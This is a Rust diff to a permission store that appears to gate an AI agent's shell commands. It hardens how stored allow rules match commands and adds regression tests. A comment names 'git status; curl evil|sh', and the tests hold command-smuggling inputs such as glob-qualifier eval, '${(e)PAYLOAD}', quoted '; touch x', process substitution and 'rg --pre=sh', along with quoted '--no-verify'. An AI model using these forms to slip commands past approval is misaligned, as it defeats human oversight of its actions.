@@ -9,6 +9,7 @@ use std::path::{Path, PathBuf};
 use std::sync::{LazyLock, Mutex};
 
 use crate::cli_options::PermissionMode;
+use agiworkforce_sandbox_policy::shell_line::{plain_commands, Connector};
 
 // AUDIT-FIX: C-2, token-prefix match prevents `git status; curl evil|sh` slipping past a `git status` allow.
 fn token_prefix_matches(entry: &str, candidate_tokens: &[&str]) -> bool {
@@ -41,6 +42,45 @@ fn command_contains_shell_metachar(command: &str) -> bool {
     command.contains('\n')
         || command.contains('\r')
         || command.split_whitespace().any(contains_shell_metachar)
+}
+
+/// The words of `command` when it is one plain invocation a stored allow can
+/// stand for, by the same test that lets an exec-policy rule waive the prompt
+/// ([`crate::features::exec::exec_policy::a_rule_may_cover`]).
+fn plain_invocation(command: &str) -> Option<Vec<String>> {
+    let commands = plain_commands(command)?;
+    let [only] = commands.as_slice() else {
+        return None;
+    };
+    (only.then == Connector::Sequence && crate::features::exec::exec_policy::a_rule_may_cover(only))
+        .then(|| only.argv.clone())
+}
+
+/// The words a stored command rule names, read by the same reader as the
+/// command it is matched against, so a rule saved as `git commit -m 'fix bug'`
+/// still names the words that command runs with.
+fn rule_words(rule: &str) -> Option<Vec<String>> {
+    let commands = plain_commands(rule)?;
+    let [only] = commands.as_slice() else {
+        return None;
+    };
+    Some(only.argv.clone())
+}
+
+fn rule_covers(rule: &str, argv: &[String]) -> bool {
+    rule_words(rule).is_some_and(|words| argv.starts_with(&words))
+}
+
+/// Turns the repository's hooks off, read on the raw text and on each word as
+/// the program receives it, so quoting the flag does not hide it.
+fn turns_hooks_off(text: &str) -> bool {
+    crate::safety::bypasses_git_hooks(text)
+        || plain_commands(text).is_some_and(|commands| {
+            commands
+                .iter()
+                .flat_map(|command| &command.argv)
+                .any(|word| crate::safety::bypasses_git_hooks(word))
+        })
 }
 
 fn normalize_rule(prefix: &str) -> Option<String> {
@@ -459,11 +499,12 @@ impl PermissionStore {
             }
         }
 
+        let argv = plain_invocation(trimmed)?;
         for allowed in self.always_allow.iter().chain(self.session_allow.iter()) {
             if open_ended_allow_error(allowed).is_some() {
                 continue;
             }
-            if token_prefix_matches(allowed, &candidate_tokens) {
+            if token_prefix_matches(allowed, &candidate_tokens) && rule_covers(allowed, &argv) {
                 return Some(true);
             }
         }
@@ -497,11 +538,15 @@ impl PermissionStore {
             return None;
         }
 
-        if let Some(decision) = self.check(command_program) {
-            return Some(decision);
-        }
-        match self.check(base_cmd) {
-            Some(true) if base_cmd != command_program => None,
+        let decision = match self.check(command_program) {
+            Some(decision) => Some(decision),
+            None => match self.check(base_cmd) {
+                Some(true) if base_cmd != command_program => None,
+                decision => decision,
+            },
+        };
+        match decision {
+            Some(true) if plain_invocation(command).is_none() => None,
             decision => decision,
         }
     }
@@ -513,16 +558,19 @@ impl PermissionStore {
     /// bypass has to be named by the rule that allows it.
     pub fn check_command_allowing_hook_bypass(&self, command: &str) -> Option<bool> {
         let decision = self.check_command(command);
-        if decision != Some(true) || !crate::safety::bypasses_git_hooks(command) {
+        if decision != Some(true) || !turns_hooks_off(command) {
             return decision;
         }
+        let argv = plain_invocation(command)?;
         let tokens: Vec<&str> = command.split_whitespace().collect();
         let named = self
             .always_allow
             .iter()
             .chain(self.session_allow.iter())
             .any(|rule| {
-                crate::safety::bypasses_git_hooks(rule) && token_prefix_matches(rule, &tokens)
+                turns_hooks_off(rule)
+                    && token_prefix_matches(rule, &tokens)
+                    && rule_covers(rule, &argv)
             });
         named.then_some(true)
     }
@@ -1603,5 +1651,58 @@ mod tests {
         assert_eq!(store.check_command("/bin/bash deploy.sh"), None);
         assert_eq!(store.check_command("python3 -m http.server"), None);
         assert_eq!(store.check_command("python3 -m pytest -q"), Some(true));
+    }
+
+    #[test]
+    fn a_session_allow_covers_only_a_plain_invocation() {
+        let mut store = PermissionStore::default();
+        store.allow_session("cargo test");
+        store.allow_session("git commit");
+        store.allow_session("rg foo");
+        for command in [
+            "cargo test *(e:'touch x':)",
+            "cargo test ${(e)PAYLOAD}",
+            "cargo test $'\\'' ; touch x #'",
+            "cargo test <(python3 planted.py)",
+            "rg foo *",
+            "rg foo --pre=sh x",
+        ] {
+            assert_eq!(store.check_command(command), None, "`{command}`");
+            assert_eq!(
+                store.check_command_allowing_hook_bypass(command),
+                None,
+                "`{command}`"
+            );
+        }
+        assert_eq!(
+            store.check_command_allowing_hook_bypass("git commit '--no-verify'"),
+            None
+        );
+        assert_eq!(
+            store.check_command_allowing_hook_bypass("git commit \"--no-verify\" -m wip"),
+            None
+        );
+        assert_eq!(store.check_command("cargo test --workspace"), Some(true));
+        assert_eq!(store.check_command("rg foo src/*"), Some(true));
+        assert_eq!(
+            store.check_command_allowing_hook_bypass("git commit -m 'fix bug'"),
+            Some(true)
+        );
+    }
+
+    #[test]
+    fn a_program_fallback_does_not_allow_what_the_whole_command_could_not() {
+        let mut store = PermissionStore::default();
+        store.allow_always("cargo");
+        assert_eq!(store.check_command("cargo test *(e:'touch x':)"), None);
+        assert_eq!(store.check_command("cargo build"), Some(true));
+    }
+
+    #[test]
+    fn a_session_allow_with_quoted_words_still_covers_the_same_command() {
+        let mut store = PermissionStore::default();
+        store.allow_session("git commit -m 'fix bug'");
+        assert_eq!(store.check_command("git commit -m 'fix bug'"), Some(true));
+        assert_eq!(store.check_command("git commit -m 'fix bug' > out"), None);
     }
 }
